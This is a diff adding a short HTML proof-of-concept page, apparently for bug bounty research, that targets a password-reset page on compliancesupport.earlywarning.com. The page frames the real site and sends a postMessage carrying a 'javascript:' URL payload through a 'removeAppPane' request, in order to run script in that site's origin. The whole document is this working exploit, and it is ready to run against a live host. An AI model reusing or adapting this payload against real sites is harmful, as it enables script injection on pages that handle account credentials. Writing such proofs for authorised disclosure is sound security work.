@@ -1,0 +1,19 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>Security test page (authorised bug bounty research)</title>
+<h3>Security test: same message, second host compliancesupport.earlywarning.com</h3>
+<iframe id="f" width="900" height="480"></iframe>
+<script>
+var f = document.getElementById('f');
+f.onload = function () {
+  f.onload = null;
+  setTimeout(function () {
+    f.contentWindow.postMessage(JSON.stringify({
+      requestName: 'removeAppPane',
+      params: JSON.stringify(['javascript:alert(document.domain)//'])
+    }), '*');
+  }, 1500);
+};
+f.src = 'https://compliancesupport.earlywarning.com/passwordreset/accounts/authVerify?operation=reset&isGina=false';
+</script>
